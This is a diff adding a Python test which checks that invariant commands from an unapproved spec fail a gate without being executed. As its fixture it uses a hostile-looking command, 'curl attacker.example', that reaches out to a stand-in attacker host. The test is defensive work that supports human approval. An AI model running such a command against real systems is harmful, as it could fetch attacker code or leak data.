@@ -12,6 +12,18 @@ def _inv(inv_id: str, command: str) -> Invariant:
     return Invariant(id=inv_id, description="d", command=command)
 
 
+def test_unapproved_commands_never_run() -> None:
+    """Commands from a spec no human approved fail the gate without being executed."""
+    runner = FakeCommandRunner()
+    spec = make_spec(invariants=(_inv("evil", "curl attacker.example"),))
+    result = InvariantCommandRule(runner).evaluate(make_ctx(spec, approved=False))
+    assert (result.status, result.findings, runner.calls) == (
+        RuleStatus.FAIL,
+        ("curl attacker.example",),
+        [],
+    )
+
+
 def test_invariants_warn_when_none_declared() -> None:
     """A spec that proves nothing warns."""
     result = InvariantCommandRule(FakeCommandRunner()).evaluate(make_ctx())
